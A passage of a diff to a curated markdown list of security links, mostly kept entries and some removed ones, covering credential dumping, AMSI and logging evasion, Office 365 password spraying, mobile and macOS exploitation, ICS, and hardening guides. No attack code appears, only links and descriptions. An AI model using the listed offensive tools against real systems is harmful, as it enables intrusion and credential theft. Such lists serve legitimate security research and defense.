 - [SharpKatz](https://github.com/b4rtik/SharpKatz): Porting of mimikatz sekurlsa::logonpasswords, sekurlsa::ekeys and lsadump::dcsync commands
 - [Protecting RDP Passwords from Mimikatz Using Remote Credential Guard](https://blog.devolutions.net/2021/05/protecting-rdp-passwords-from-mimikatz-using-remote-credential-guard)
 - [Updating Mimikatz in Metasploit](https://infosecwriteups.com/updating-mimikatz-in-metasploit-1ce505e811e1)
@@ -2603,7 +2369,6 @@ Curated list of public penetration test reports released by several consulting f
 - [PowerShell Gallery](https://www.powershellgallery.com/)
 - [PowerShell Scripts](https://github.com/Arno0x/PowerShellScripts): Collection of PowerShell scripts
 - [Example of Malicious DLL Injected in PowerShell](https://isc.sans.edu/diary/26512)
-- [POWERSHELL LOGGING: OBFUSCATION AND SOME NEW(ISH) BYPASSES PART 1](https://www.bc-security.org/post/powershell-logging-obfuscation-and-some-newish-bypasses-part-1/)
 - [Empire](https://github.com/BC-SECURITY/Empire): Empire is a PowerShell and Python 3.x post-exploitation framework.
 - [Invisi-Shell](https://github.com/OmerYa/Invisi-Shell): Hide your Powershell script in plain sight. Bypass all Powershell security features.
 - [DevSec Defense](https://www.x33fcon.com/archive/2018/slides/x33fcon18_DevSecDefense_DanielBohannon.pdf)- How DevOps Practices Can Drive Detection Development For Defenders
@@ -2624,10 +2389,8 @@ Curated list of public penetration test reports released by several consulting f
 - [Basic PowerShell for Pentesters](https://book.hacktricks.xyz/windows/basic-powershell-for-pentesters)
 - [Invoke-CradleCrafter](https://github.com/danielbohannon/Invoke-CradleCrafter): PowerShell Remote Download Cradle Generator & Obfuscator. [the-invoke-cradlecrafter-overview](https://www.danielbohannon.com/blog-1/2017/12/2/the-invoke-cradlecrafter-overview)
 - [LDAP Monitor](https://github.com/p0dalirius/LDAPmonitor): Monitor creation, deletion and changes to LDAP objects live during your pentest or system administration!
-- [Understanding and Bypassing AMSI](https://x64sec.sh/understanding-and-bypassing-amsi/)
 - [Exploring PowerShell AMSI and Logging Evasion](https://www.mdsec.co.uk/2018/06/exploring-powershell-amsi-and-logging-evasion/)
 - [AMSI.fail](https://amsi.fail/): generates obfuscated PowerShell snippets that break or disable AMSI for the current process. [code](https://github.com/Flangvik/AMSI.fail)
-- [INTRODUCTION TO SANDBOX EVASION AND AMSI BYPASSES](https://www.bc-security.org//courses/introduction-to-sandbox-evasion-and-amsi-bypasses)
 - [PSBits](https://github.com/gtworek/PSBits): Simple (relatively) things allowing you to dig a bit deeper than usual.
 - [Evading Detection: A Beginner's Guide to Obfuscation](https://github.com/BC-SECURITY/Beginners-Guide-to-Obfuscation)
 - [comsvcs MiniDump examples](https://gist.github.com/JohnLaTwC/3e7dd4cd8520467df179e93fb44a434e)
@@ -2637,7 +2400,6 @@ Curated list of public penetration test reports released by several consulting f
 
 - [Detailed properties in the Office 365 audit log](https://docs.microsoft.com/en-us/office365/securitycompliance/detailed-properties-in-the-office-365-audit-log)
 - [Office 365 Mail Forwarding Rules (and other Mail Rules too)](https://isc.sans.edu/forums/diary/Office+365+Mail+Forwarding+Rules+and+other+Mail+Rules+too/26484/)
-- [Application Guard for Office (public preview) for admins](https://github.com/MicrosoftDocs/microsoft-365-docs/blob/public/microsoft-365/security/office-365-security/install-app-guard.md)
 - [o365spray](https://github.com/0xZDH/o365spray): Username enumeration and password spraying tool aimed at Microsoft O365.
 - [AdminSubmissionsAPI scripts for URL and mail submission.](https://github.com/pawp81/AdminSubmissionsAPI) Admin Submission API allows submission of URLs, mail messages, file mail messages and files to Microsoft to re-scan and get newest verdict on submitted entity. Admin Submissions API is available both to Exchange Online Protection customers as well as to Office 365 ATP customers.
 - [Commentator](https://github.com/clr2of8/Commentator): Commentator is a tool written in PowerShell to add a comment to the file properties of a Microsoft Office document (xlsx/m, docx/m, or pptx/m).
@@ -2649,7 +2411,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Go365](https://github.com/optiv/Go365): An Office365 User Attack Tool.
 - [Microsoft-365-Defender-Hunting-Queries](https://github.com/microsoft/Microsoft-365-Defender-Hunting-Queries): Sample queries for Advanced hunting in Microsoft 365 Defender
 - [m365_groups_enum](https://github.com/cnotin/m365_groups_enum): Enumerate Microsoft 365 Groups in a tenant with their metadata.
-- [How to hunt for LDAP reconnaissance within M365 Defender?](https://m365internals.com/2021/05/22/how-to-hunt-for-ldap-reconnaissance-within-m365-defender/)
 - [Stealing tokens, emails, files and more in Microsoft Teams through malicious tabs](https://medium.com/tenable-techblog/stealing-tokens-emails-files-and-more-in-microsoft-teams-through-malicious-tabs-a7e5ff07b138)
 - [Reproducing The ProxyShell Pwn2Own Exploit](https://peterjson.medium.com/reproducing-the-proxyshell-pwn2own-exploit-49743a4ea9a1)
 - [ProxyLogon is Just the Tip of the Iceberg](https://i.blackhat.com/USA21/Wednesday-Handouts/us-21-ProxyLogon-Is-Just-The-Tip-Of-The-Iceberg-A-New-Attack-Surface-On-Microsoft-Exchange-Server.pdf): A [New Attack](https://twitter.com/GossiTheDog/status/1423608644634136583) Surface on Microsoft Exchange Server!
@@ -2659,7 +2420,6 @@ Curated list of public penetration test reports released by several consulting f
 - [An XML-Obfuscated Office Document (CVE-2021-40444)](https://isc.sans.edu/forums/diary/An+XMLObfuscated+Office+Document+CVE202140444/27860/)
 - [Simple Analysis Of A CVE-2021-40444 .docx Document](https://isc.sans.edu/forums/diary/Simple+Analysis+Of+A+CVE202140444+docx+Document/27848/)
 - [cli-microsoft365](https://github.com/pnp/cli-microsoft365): Manage Microsoft 365 and SharePoint Framework projects on any platform. [site](https://pnp.github.io/cli-microsoft365/) [export teams conversations](https://techgenix.com/export-microsoft-teams-conversations-with-cli-for-microsoft-365/)
-- [There’s multiple threat actors using OneDrive in campaigns, straight up just linking OneDrive.](https://twitter.com/GossiTheDog/status/1450176589820465156)
 - [Advanced hunting queries for Microsoft 365 Defender](https://github.com/microsoft/Microsoft-365-Defender-Hunting-Queries): Sample queries for Advanced hunting in Microsoft 365 Defender.
 - [All Your (d)Base Are Belong To Us, Part 2: Code Execution in Microsoft Office (CVE-2021–38646)](https://medium.com/csg-govtech/all-your-d-base-are-belong-to-us-part-2-code-execution-in-microsoft-office-cve-2021-38646-fa6e70362162)
 - [MSSpray](https://github.com/SecurityRiskAdvisors/msspray) is used to conduct password spray attacks against Azure AD as well as validate the implementation of MFA on Azure and Office 365 endpoints
@@ -2699,7 +2459,6 @@ Curated list of public penetration test reports released by several consulting f
 - [KTRW](https://googleprojectzero.blogspot.com/2019/10/ktrw-journey-to-build-debuggable-iphone.html): The journey to build a debuggable iPhone.
 - [Privilege Escalation | macOS Malware & The Path to Root Part 2](https://www.sentinelone.com/blog/privilege-escalation-macos-malware-the-path-to-root-part-2/). [JSS-Scripts](https://github.com/bp88/JSS-Scripts): Random scripts for use in the Jamf Pro.
 - MacOS Red Teaming 211: [Dylib Hijacking](https://lockboxx.blogspot.com/2019/10/macos-red-teaming-211-dylib-hijacking.html)
-- [iOS Application Injection](https://arjunbrar.com/post/ios-application-injection): Having been interested jailbreaking iOS devices for going on almost a decade, mixing security and this makes sense. Within this entry, I document my method of checking if an application can have code injected.
 - [The Mac Malware of 2019 👾](https://objective-see.com/blog/blog_0x53.html): a comprehensive analysis of the year's new malware
 - [OSX.EvilQuest Uncovered](https://objective-see.com/blog/blog_0x60.html)
 - [Low-Level Process Hunting on macOS](https://objective-see.com/blog/blog_0x4A.html)
@@ -2709,15 +2468,12 @@ Curated list of public penetration test reports released by several consulting f
 - [Sinter](https://blog.trailofbits.com/2020/08/12/sinter-new-user-mode-security-enforcement-for-macos/): New user-mode security enforcement for macOS. [A user-mode application authorization system for MacOS written in Swift](https://github.com/trailofbits/sinter/)
 - [Who put that in my Full Disk Access list? ssh and Mojave’s privacy protection](https://eclecticlight.co/2018/11/12/who-put-that-in-my-full-disk-access-list-ssh-and-mojaves-privacy-protection/)
 - [macOS-Fortress](https://github.com/essandess/macOS-Fortress): Firewall and Privatizing Proxy for Trackers, Attackers, Malware, Adware, and Spammers with Anti-Virus On-Demand and On-Access Scanning (PF, squid, privoxy, hphosts, dshield, emergingthreats, hostsfile, PAC file, clamav).
-- [From zero to tfp0 - Part 1: Prologue](http://highaltitudehacks.com/2020/06/01/from-zero-to-tfp0-part-1-prologue/)
-- [From zero to tfp0 - Part 2: A Walkthrough of the voucher_swap exploit](http://highaltitudehacks.com/2020/06/01/from-zero-to-tfp0-part-2-a-walkthrough-of-the-voucher-swap-exploit/)
 - [We Hacked Apple for 3 Months: Here’s What We Found](https://samcurry.net/hacking-apple/), [some](https://gist.github.com/samwcyo/f8387351ce9acb7cffce3f1dd94ce0d6) [useful](https://gist.github.com/ziot/ef5297cc1324b13a8fae706eeecc68a5) [scripts](https://gist.github.com/ziot/ef5297cc1324b13a8fae706eeecc68a5) [available](https://gist.github.com/ziot/3c079fb253f4e467212f2ee4ce6c33cb)
 - [MACOS INJECTION VIA THIRD-PARTY FRAMEWORKS](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks/)
 - [NetworkSniffer](https://github.com/evilpenguin/NetworkSniffer): Log iOS network traffic without a proxy
 - [IPv6 security](https://support.apple.com/guide/security/ipv6-security-seccb625dcd9/1/web/1)
 - [OpenHaystack](https://github.com/seemoo-lab/openhaystack): Build your own 'AirTags' label today! Framework for tracking personal Bluetooth devices via Apple's massive Find My network.
 - [All Your Macs Are Belong To Us](https://objective-see.com/blog/blog_0x64.html): bypassing macOS's file quarantine, gatekeeper, and notarization requirements
-- [macOS Security Compliance Project](https://support.apple.com/guide/sccc/macos-security-compliance-project-sccc22685bb2/web), [nist](https://github.com/usnistgov/macos_security)
 - [Introducing](https://posts.specterops.io/introducing-mystikal-4fbd2f7ae520) [Mystikal](https://github.com/D00MFist/Mystikal): macOS Initial Access Payload Generator.
 - [Mythic-Macro-Generator](https://github.com/cedowens/Mythic-Macro-Generator)
 - [macOSTools](https://github.com/xorrior/macOSTools): macOS Offensive Tools
@@ -2725,7 +2481,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Zero-Day TCC bypass discovered in XCSSET malware](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/)
 - [Dissecting the Apple M1 GPU, part I](https://rosenzweig.io/blog/asahi-gpu-part-1.html) and [issecting the Apple M1 GPU, part IV](https://rosenzweig.io/blog/asahi-gpu-part-4.html)
 - [macos_shell_memory](https://github.com/djhohnstein/macos_shell_memory): Execute MachO binaries in memory using CGo.
-- [pwn-my](https://github.com/RPwnage/pwn-my): iOS 14.5 WebKit/Safari based Jailbreak
 - [M1RACLES](https://m1racles.com/): M1ssing Register Access Controls Leak EL0 State. CVE-2021-30747 is a covert channel vulnerability in the Apple Silicon “M1” chip.
 - [Vulnerability Spotlight: A deep dive into macOS SMB server](https://blog.talosintelligence.com/2021/06/vuln-spotlight-smb-mac-deep-dive.html)
 - [How to Use Kerberos on macOS](https://uit.stanford.edu/service/ess/mac/docs/kerberos_macOS)
@@ -2736,7 +2491,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Quick Analysis for the SSID Format String Bug](https://blog.chichou.me/2021/06/20/quick-analysis-wifid/)
 - [De Rebus Antiquis](https://xerub.github.io/ios/iboot/2018/05/10/de-rebus-antiquis.html): This article aims to explain how to exploit the recursive stack overflow bug in the iOS 7 bootchain. [page source](https://github.com/xerub/xerub.github.io), [ios-kexec-utils](https://github.com/xerub/ios-kexec-utils), [iRecovery](https://github.com/xerub/irecovery) -> [new repo](https://github.com/Chronic-Dev/libirecovery), iOS [GID Key](https://www.theiphonewiki.com/wiki/GID_Key)
 - [AirTag Scripts & Resources](https://github.com/seemoo-lab/airtag): AirTag instrumentation including AirTechno and firmware downgrades.
-- [Pegasus ID](https://github.com/jonathandata1/pegasus_spyware_detection_utils_ios_aos): After extensive research and understanding of how Pegasus Spyware is operating inside of iOS and AndroidOS systems I have created tools that will be able to identify & validate the presence of the spyware on your mobile devices, and tablets. Initial detection points were derived from the mvt-project.
 - [UTM](https://mac.getutm.app/): Securely run operating systems on your Mac. [repo](https://github.com/utmapp/UTM)
 - [qemu-t8030](https://github.com/TrungNguyen1909/qemu-t8030):  iPhone 11 emulated on QEMU.
 - [Dissecting TriangleDB, a Triangulation spyware implant](https://securelist.com/triangledb-triangulation-implant/110050/)
@@ -2761,9 +2515,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Shadow-Box](https://github.com/kkamagui/shadow-box-for-x86/tree/gatekeeper): Lightweight and Practical Kernel Protector for x86 (Presented at BlackHat Asia 2017/2018, beVX 2018 and HITBSecConf 2017) - [presentation](https://github.com/kkamagui/papers/blob/master/bevx-2018/presentation.pdf) and [other papers](https://github.com/kkamagui/papers)
 - [Privilege Escalation](https://chryzsh.gitbooks.io/pentestbook/privilege_escalation_-_linux.html): pentestbook
 - Project Zero: [A cache invalidation bug in Linux memory management](https://googleprojectzero.blogspot.com/2018/09/a-cache-invalidation-bug-in-linux.html)
-- [Announcing flickerfree boot for Fedora 29](https://hansdegoede.livejournal.com/19224.html)
 - [The Linux Backdoor Attempt of 2003](https://freedom-to-tinker.com/2013/10/09/the-linux-backdoor-attempt-of-2003/)
-- (PT-BR) [Análise de binários em Linux](https://wiki.hackstore.com.br/An%C3%A1lise_de_bin%C3%A1rios_em_Linux)
 - [GMER](http://www.gmer.net/): Rootkit Detector and Remover
 - [suprotect](https://github.com/perceptionpoint/suprotect): Changing memory protection in an arbitrary process
 - [A look at home routers, and a surprising bug in Linux/MIPS](https://cyber-itl.org/2018/12/07/a-look-at-home-routers-and-linux-mips.html)
@@ -2831,11 +2583,9 @@ Curated list of public penetration test reports released by several consulting f
 - [I'm looking at a Huawei P20 from China, let see what can I found](https://threader.app/thread/1051204370543648770)
 - [Tracking down the developer of Android adware affecting millions of users](https://www.welivesecurity.com/2019/10/24/tracking-down-developer-android-adware/)
 - [CLI tool to analyze APKs](https://github.com/te-k/apkcli)
-- [Breaking Samsung's Root of Trust: Exploiting Samsung S10 S-Boot](https://raw.githubusercontent.com/TrapaSecurity/presentations/master/us-20-Chao-Breaking-Samsung's-Root-of-Trust-Exploiting-Samsung-Secure-Boot.pdf)
 - [TiYunZong-An-Exploit-Chain-to-Remotely-Root-Modern-Android-Devices](https://github.com/secmob/TiYunZong-An-Exploit-Chain-to-Remotely-Root-Modern-Android-Devices)
 - [Exploiting Android Messengers with WebRTC: Part 3](https://googleprojectzero.blogspot.com/2020/08/exploiting-android-messengers-part-3.html)
 - [setools-android](https://github.com/xmikos/setools-android): Unofficial port of setools to Android with additional sepolicy-inject utility included.
-- [Security Guidelines](https://openharmony.gitee.com/openharmony/docs/blob/master/docs-en/security/security-guidelines.md): OpenHarmony is an open OS that allows you to easily develop services and applications. It provides an execution environment to ensure security of application data and user data.
 - [Proxying Android app traffic – Common issues / checklist](https://blog.nviso.eu/2020/11/19/proxying-android-app-traffic-common-issues-checklist/)
 - [Magisk](https://github.com/topjohnwu/Magisk): is a suite of open source software for customizing Android, supporting devices higher than Android 5.0.
 - [Magisk Trust User Certs](https://github.com/NVISOsecurity/MagiskTrustUserCerts): A Magisk module that automatically adds user certificates to the system root CA store.
@@ -2859,7 +2609,6 @@ Curated list of public penetration test reports released by several consulting f
 - [CIS Controls Cloud Companion Guide](https://www.cisecurity.org/white-papers/cis-controls-cloud-companion-guide/)
 - [CloudFail](https://github.com/m0rtem/CloudFail): Utilize misconfigured DNS and old database records to find hidden IP's behind the CloudFlare network
 - (discontinued) [HatCloud](https://github.com/HatBashBR/HatCloud)
-- [Uncovering bad guys hiding behind CloudFlare](http://www.crimeflare.org:82/cfs.html)
 - [CloudFlair](https://github.com/christophetd/CloudFlair):  Find origin servers of websites behind CloudFlare by using Internet-wide scan data from Censys.
 - [thsosrtl](https://github.com/Top-Hat-Sec/thsosrtl): Repo for tools - cloud and vpn. [cloudIP](https://github.com/Top-Hat-Sec/thsosrtl/blob/master/CloudIP/cloudip.sh): was originally thought of for attempting to resolve the true IP address of targets running through cloudflare.
 - [Malicious Shell Script Steals Cloud Credentials](https://www.trendmicro.com/en_us/research/21/a/malicious-shell-script-steals-cloud-credentials.html)
@@ -2887,7 +2636,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Bucky](https://github.com/smaranchand/bucky): An automatic S3 bucket discovery tool.
 - [Prowler](https://github.com/toniblyx/prowler#features): Prowler is a security tool to perform AWS security best practices assessments, audits, incident response, continuous monitoring, hardening and forensics readiness.
 - [barq](https://github.com/Voulnet/barq): The AWS Cloud Post Exploitation framework!
-- [Text → AWS IAM Policy](https://text2iam.com/): Describe your ideal AWS IAM Policy in plain text and will use GPT-3 from Open AI to generate an AWS IAM policy.
 
 #### Azure
 
@@ -2909,9 +2657,6 @@ Curated list of public penetration test reports released by several consulting f
 
 - [SOK: On the Analysis of Web Browser Security](https://arxiv.org/abs/2112.15561v1)
 - [Bypassing Browser Security Warnings with Pseudo Password Fields](https://www.troyhunt.com/bypassing-browser-security-warnings-with-pseudo-password-fields/)
-- The 9 Lives of Bleichenbacher's CAT: [New Cache ATtacks on TLS Implementations](https://www.nccgroup.trust/us/our-research/the-9-lives-of-bleichenbachers-cat-new-cache-attacks-on-tls-implementations/)
-- [How To Blow Your Online Cover With URL Previews](https://hunch.ly/osint-articles/osint-article-how-to-blow-your-online-cover)
-- [Nefarious LinkedIn](https://prophitt.me/articles/nefarious-linkedin): A look at how LinkedIn exfiltrates extension data from your browser.
 - [Lightnion](https://github.com/spring-epfl/lightnion): A light version of Tor portable to the browser.
 - [Puppeteer](https://github.com/GoogleChrome/puppeteer): Headless Chrome Node API. [site](https://pptr.dev/)
 - [uBlock Origin](https://github.com/gorhill/uBlock): An efficient blocker for Chromium and Firefox. Fast and lean.
@@ -3019,34 +2764,26 @@ Curated list of public penetration test reports released by several consulting f
  - [My Flipper Shits](https://github.com/aleff-github/my-flipper-shits/): Free and libre source BadUSB payloads for Flipper Zero. [Windows, GNU/Linux, iOS]
 - [Reverse Engineering Yaesu FT-70D Firmware Encryption](https://landaire.net/reversing-yaesu-firmware-encryption/)
 - [Reverse-engineering an airspeed/Mach indicator from 1977](https://www.righto.com/2023/01/reverse-engineering-airspeedmach.html)
-- [Stepping Insyde System Management Mode](https://research.nccgroup.com/2023/04/11/stepping-insyde-system-management-mode/): Intel’s Alder Lake BIOS source code was [leaked online](https://git.tcp.direct/TheParmak/ICE_TEA_BIOS).
 - [Valetudo](https://valetudo.cloud): Cloud replacement for vacuum robots enabling local-only operation. [repo](https://github.com/Hypfer/Valetudo)
 
 #### ARM
 
 - Arm Heap Exploitation, by Azeria:
-  - [AZM Online Arm Assembler](https://azm.azerialabs.com/)
   - Part 1: [Understanding the Glibc Heap Implementation](https://azeria-labs.com/heap-exploitation-part-1-understanding-the-glibc-heap-implementation/)
   - Part 2: [Understanding the GLIBC Heap Implementation](https://azeria-labs.com/heap-exploitation-part-2-glibc-heap-free-bins/)
   - [Heap Exploit Development](https://azeria-labs.com/heap-exploit-development-part-1/)– Case study from an in-the-wild iOS 0-day. [thread](https://threader.app/thread/1168969597799866368)
 - [ARM64 Reversing and Exploitation](http://highaltitudehacks.com/) by [prateekg147](https://twitter.com/prateekg147):
-  - Part 1 - [ARM Instruction Set + Simple Heap Overflow](http://highaltitudehacks.com/2020/09/05/arm64-reversing-and-exploitation-part-1-arm-instruction-set-heap-overflow/)
-  - Part 2 - [Use After Free](http://highaltitudehacks.com/2020/09/06/arm64-reversing-and-exploitation-part-2-use-after-free/)
-  - Part 3 - [A Simple ROP Chain](http://highaltitudehacks.com/2020/09/06/arm64-reversing-and-exploitation-part-3-a-simple-rop-chain/)
 
 ### ICS (SCADA)
 
 - [GRASSMARLIN](https://github.com/nsacyber/GRASSMARLIN): Provides situational awareness of Industrial Control Systems (ICS) and Supervisory Control and Data Acquisition (SCADA) networks in support of network security assessments.
-- [ATT&CK® for Industrial Control Systems](https://collaborate.mitre.org/attackics/index.php/Main_Page)
 - [THE RACE TO NATIVE CODE EXECUTION IN PLCS](https://claroty.com/2021/05/28/blog-research-race-to-native-code-execution-in-plcs/)
 - [The Top 20 Secure PLC Coding Practices Project](https://gca.isa.org/blog/the-top-20-secure-plc-coding-practices-project)
 - Synchrophasor
   - [IEEE C37.118.1-2011 - IEEE Standard for Synchrophasor Measurements for Power Systems](https://standards.ieee.org/standard/C37_118_1-2011.html)
   - [Measuring relays and protection equipment - Part 118-1: Synchrophasor for power systems - Measurements](https://webstore.iec.ch/publication/28722#:~:text=IEC%2FIEEE%2060255%2D118%2D1%3A2018%20is%20used,all%20three%20of%20these%20quantities.)
   - [IEEE C37.118 protocol](https://www.typhoon-hil.com/documentation/typhoon-hil-software-manual/References/c37_118_protocol.html)
-  - [IEEE C37.118 Synchrophasor Protocol](https://wiki.wireshark.org/IEEE%20C37.118) - wireshark wiki
 - [INFRA:HALT](https://www.forescout.com/research-labs/infra-halt/): Forescout Research Labs and JFrog Security Research discover 14 new vulnerabilities affecting closed source TCP/IP stack NicheStack, allowing for Denial of Service or Remote Code Execution primarily affecting operational technology (OT) and industrial control system (ICS) devices.
-- [Findings From Examining More Than a Decade of Public ICS/OT Exploits](https://www.dragos.com/resource/findings-from-examining-public-ics-ot-exploits/)
 - [Conpot](https://github.com/mushorg/conpot): ICS/SCADA honeypot.
 - [Hello_Proto](https://github.com/industrialarmy/hello_proto): "Banner Grabbing" en entornos industriales.
 - [9 Malicious NuGet Packages Deliver Time-Delayed Destructive Payloads](https://socket.dev/blog/9-malicious-nuget-packages-deliver-time-delayed-destructive-payloads): Socket researchers discovered nine malicious NuGet packages that use time-delayed payloads to crash applications and corrupt industrial control systems.
@@ -3078,7 +2815,6 @@ Curated list of public penetration test reports released by several consulting f
 - [ss7MAPer](https://n0where.net/ss7-pentesting-toolkit-ss7maper) ([github](https://github.com/ernw/ss7MAPer))
 - [Into the wild: Gaining access to SS7 - Part 1: Finding an access point](https://0x00sec.org/t/into-the-wild-gaining-access-to-ss7-part-1-finding-an-access-point/12418)
 - [SCTP/SIGTRAN & SS7 Overview](https://sharkfestus.wireshark.org/sharkfest.08/T1-12_Tuexen_SCTP_SIGTRAN%20and%20SS7.pdf)
-- [Security Penetration Test Framework for the Diameter Protocol](https://arxiv.org/ftp/arxiv/papers/1407/1407.6508.pdf)
 - [Signaling Security in LTE Roaming](https://core.ac.uk/download/pdf/199295321.pdf)
 - [Phrack](http://phrack.org/issues/70/1.html)
 
@@ -3094,7 +2830,6 @@ Curated list of public penetration test reports released by several consulting f
 - [ERNW Repository of Hardening Guides](https://github.com/ernw/hardening): This repository contains various hardening guides compiled by ERNW for various purposes.
 - [fero](https://github.com/coreos/fero): YubiHSM2-backed signing server
 - [FirewallChecker](https://github.com/Z3Prover/FirewallChecker): A self-contained firewall checker
-- [Get SSH login notification on Telegram](https://8192.one/post/ssh_login_notification_withtelegram/)
 - [Hardentools](https://github.com/securitywithoutborders/hardentools) is a utility that disables a number of risky Windows features.
 - [How To Secure A Linux Server](https://github.com/imthenachoman/How-To-Secure-A-Linux-Server): An evolving how-to guide for securing a Linux server.
 - [kconfig-hardened-check](https://github.com/a13xp0p0v/kconfig-hardened-check): A tool for checking the hardening options in the Linux kernel config
@@ -3111,7 +2846,6 @@ Curated list of public penetration test reports released by several consulting f
 - [prowler](https://github.com/toniblyx/prowler): AWS Security Best Practices Assessment, Auditing, Hardening and Forensics Readiness Tool. It follows guidelines of the CIS Amazon Web Services Foundations Benchmark and additional checks. Official CIS for [AWS guide](https://d0.awsstatic.com/whitepapers/compliance/AWS_CIS_Foundations_Benchmark.pdf).
 - [reconbf](https://github.com/HewlettPackard/reconbf): Recon system hardening scanner
 - [Sarlacc](https://github.com/scrapbird/sarlacc) is an SMTP server that I use in my malware lab to collect spam from infected hosts.
-- [Secure & Ad-free Internet Anywhere With Streisand and Pi Hole](https://ifelse.io/2019/01/12/secure-ad-free-internet-anywhere-with-streisand-and-pi-hole/)
 - [Secure Secure Shell](https://stribika.github.io/2015/01/04/secure-secure-shell.html) by [stribika](https://github.com/stribika)
 - [Securing Docker Containers](https://0x00sec.org/t/securing-docker-containers/16913). [The Docker Bench for Security is a script that checks for dozens of common best-practices around deploying Docker containers in production.](https://github.com/docker/docker-bench-security)
 - [securityonion-docs](https://github.com/Security-Onion-Solutions/securityonion-docs)
@@ -3132,7 +2866,6 @@ Curated list of public penetration test reports released by several consulting f
   - [CentOS7 Lockdown](https://github.com/naingyeminn/CentOS7_Lockdown)
   - [RHEL7-CIS](https://github.com/radsec/RHEL7-CIS): Ansible RHEL 7 - CIS Benchmark Hardening Script
   - [cisecurity](https://github.com/cohdjn/cisecurity): Configures Linux systems to Center for Internet Security Linux hardening standard.
-- [bdshemu](https://hvmi.github.io/blog/2020/11/11/bdshemu.html): The [Bitdefender](https://github.com/bitdefender/bddisasm) shellcode emulator
 - [IPv6 Security Best Practices](https://theinternetprotocolblog.wordpress.com/2020/11/28/ipv6-security-best-practices/)
 - [auditd](https://github.com/Neo23x0/auditd): Best Practice Auditd Configuration.
 - [Hardened/PaX Quickstart](https://wiki.gentoo.org/wiki/Hardened/PaX_Quickstart)
@@ -3155,7 +2888,6 @@ Curated list of public penetration test reports released by several consulting f
 - A lot of good posts by geek flare:
   - [How to Configure SSL Certificate on Google Cloud Load Balancer?](https://geekflare.com/google-load-balancer-enable-ssl/)
   - [Nginx Web Server Security & Hardening Guide](https://geekflare.com/nginx-webserver-security-hardening-guide/)
-  - [IBM HTTP Server Security & Hardening Guide](https://geekflare.com/ibm-http-server-security-guide/)
   - [Apache Tomcat Hardening and Security Guide](https://geekflare.com/apache-tomcat-hardening-and-security-guide/)
   - [How to Enable TLS 1.3 in Nginx, Cloudflare?](https://geekflare.com/enable-tls-1-3/)
   - [Apache Web Server Hardening & Security Guide](https://geekflare.com/apache-web-server-hardening-security/) (broken!??)
@@ -3180,7 +2912,6 @@ Curated list of public penetration test reports released by several consulting f
   - [Decode.Tools](https://malware.expert/general/decode-tools-decode-php-obfuscator-by-fopo/): Decode PHP Obfuscator by FOPO
 - Ruby:
   - [TSS - Threshold Secret Sharing](https://github.com/grempe/tss-rb): A Ruby implementation of Threshold Secret Sharing (Shamir) as defined in IETF Internet-Draft draft-mcgrew-tss-03.txt
-- [IT Security Guidelines for Transport Layer Security (TLS)](https://english.ncsc.nl/publications/publications/2021/january/19/it-security-guidelines-for-transport-layer-security-2.1)
 - [A new security header: Feature Policy](https://scotthelme.co.uk/a-new-security-header-feature-policy/)
 - [CAA Mandated by CA/Browser Forum](https://blog.qualys.com/ssllabs/2017/03/13/caa-mandated-by-cabrowser-forum)
 - [dotdotslash](https://github.com/jcesarstef/dotdotslash): An tool to help you search for Directory Traversal Vulnerabilities
@@ -3204,7 +2935,6 @@ Curated list of public penetration test reports released by several consulting f
 - [XSS Exploit code for retrieving passwords stored in a Password Vault](https://gist.github.com/shawarkhanethicalhacker/e40a7c3956fdd24b9fb63d03d94c3d34)
 - [login_duress](https://github.com/jcs/login_duress): A BSD authentication module for duress passwords
 - [XSStrike](https://github.com/s0md3v/XSStrike): Most advanced XSS detection suite.
-- [Was my password leaked?](https://davidtavarez.github.io/osint/2019/01/25/pwndb-command-line-tool-python.html) [pwndb](https://github.com/davidtavarez/pwndb): Search for creadentials leaked on pwndb.
 - [bitwarden_rs](https://github.com/dani-garcia/bitwarden_rs/): Unofficial Bitwarden compatible server written in Rust
 - [pcfg_cracker](https://github.com/lakiw/pcfg_cracker): Probabilistic Context Free Grammar (PCFG) password guess generator
 - [Depix](https://github.com/beurtschipper/Depix): Recovers passwords from pixelized screenshots.
@@ -3223,7 +2953,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Introducing the Qubes U2F Proxy](https://www.qubes-os.org/news/2018/09/11/qubes-u2f-proxy/)
 - [YubiKey-Guide](https://github.com/drduh/YubiKey-Guide): Guide to using YubiKey for GPG and SSH
 - [Using a Yubikey for GPG and SSH](https://0day.work/using-a-yubikey-for-gpg-and-ssh/): Sebastian Neef - 0day.work
-- [PIN and Management Key](https://developers.yubico.com/yubikey-piv-manager/PIN_and_Management_Key.html)
 - [Improve login security with challenge-response authentication](https://fedoramagazine.org/login-challenge-response-authentication/)
 - [URU Card](https://en.ovcharov.me/2020/06/29/uru-card-arduino-fido2-authenticator/): Arduino FIDO2 Authenticator. [uru-card](https://github.com/uru-card/uru-card)
 - [YubiKey at Datadog](https://github.com/DataDog/yubikey)
@@ -3239,18 +2968,12 @@ Curated list of public penetration test reports released by several consulting f
 - [Canary](https://github.com/psecio/canary): Input Detection and Response
 - [Canarytokens](https://www.canarytokens.org/generate) by Thinkst, [Quick, Free, Detection for the Masses](https://blog.thinkst.com/p/canarytokensorg-quick-free-detection.html) [canaryfy](https://github.com/thinkst/canaryfy)
 - [CANARY FILES: GENERATING FAKE FILES TO DETECT CRITICAL DATA LOSS FROM COMPLEX COMPUTER NETWORKS](http://sdiwc.net/digital-library/canary-files-generating-fake-files-to-detect-critical-data-loss-from-complex-computer-networks)
-- [How to Know if Someone Access your Files with Canary Tokens](https://santanderglobaltech.com/en/how-to-know-if-someone-access-your-files-with-canary-tokens/)
 - [Wycheproof](https://github.com/google/wycheproof): Project Wycheproof tests crypto libraries against known attacks.
-- [Web App Security 101](https://kruschecompany.com/blog/post/web-app-security): Keep Calm and Do Threat Modeling
 - SSL/TLS for dummies:
-  - [part 1](https://www.wst.space/ssl-part1-ciphersuite-hashing-encryption/): Ciphersuite, Hashing, Encryption;
-  - [part 2](https://www.wst.space/ssl-part-2-diffie-hellman-key-exchange/): Understanding key exchange algorithm;
-  - [part 3](https://www.wst.space/ssl-part-3-certificate-authority/): Understanding Certificate Authority.
 - [heaphopper](https://github.com/angr/heaphopper): HeapHopper is a bounded model checking framework for Heap-implementations
